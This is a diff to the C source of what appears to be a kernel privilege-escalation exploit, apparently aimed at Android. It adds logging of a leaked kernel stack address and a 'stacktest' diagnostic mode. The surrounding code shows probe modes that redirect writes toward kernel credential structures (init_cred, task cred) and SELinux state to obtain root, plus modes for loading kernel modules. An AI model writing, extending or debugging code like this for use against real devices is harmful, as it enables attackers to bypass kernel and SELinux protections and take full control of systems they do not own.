@@ -1089,6 +1089,12 @@ static void leak_own_stack(void)
     printf("[+] W stack: n=%d ok=%d lo_sp=0x%llx base=0x%llx (votes=%d/%d)\n",
            n, ok, (unsigned long long)lo, (unsigned long long)g_stack_base,
            best, ok);
+    {
+        char sb[128];
+        snprintf(sb, sizeof(sb), "w-stack-votes=%d/%d n=%d lo_sp=0x%llx base=0x%llx",
+                 best, ok, n, (unsigned long long)lo, (unsigned long long)g_stack_base);
+        mark(sb);
+    }
 }
 
 static void *w_thr(void *a)
@@ -1367,6 +1373,7 @@ int main(int argc, char **argv)
     else if (argc > 1 && !strcmp(argv[1], "rootd")) g_probe = 30;
     else if (argc > 1 && !strcmp(argv[1], "rootd3")) g_probe = 31;
     else if (argc > 1 && !strcmp(argv[1], "oracle")) g_probe = 99;
+    else if (argc > 1 && !strcmp(argv[1], "stacktest")) g_probe = 98;
     else if (argc > 1 && !strcmp(argv[1], "insmod")) g_probe = 51;
     else if (argc > 1 && !strcmp(argv[1], "sukisu")) g_probe = 52;
     /* mode 51: "insmod [ko]"  - load a module in this process, then exit
@@ -1719,6 +1726,8 @@ int main(int argc, char **argv)
         case 27: g_pc = g_text + OFF_INIT_STACK;       g_right = g_text + OFF_SELINUX_STATE; break;
         /* harmless oracle: *(boot_id alias)=pc, collateral stays in W stack scratch */
         case 99: g_pc = zval; g_right = MUNCH_BOOTID_ALIAS; break;
+        /* diagnostic only: both primary and collateral writes stay in W scratch */
+        case 98: g_pc = zval; g_right = ztgt; break;
         case 28: g_pc = g_text + OFF_INIT_CRED;         g_right = g_cur + TASK_CRED;        break;
         default: g_pc = g_text + OFF_INIT_CRED; g_right = g_cur + TASK_CRED;        break;
         }
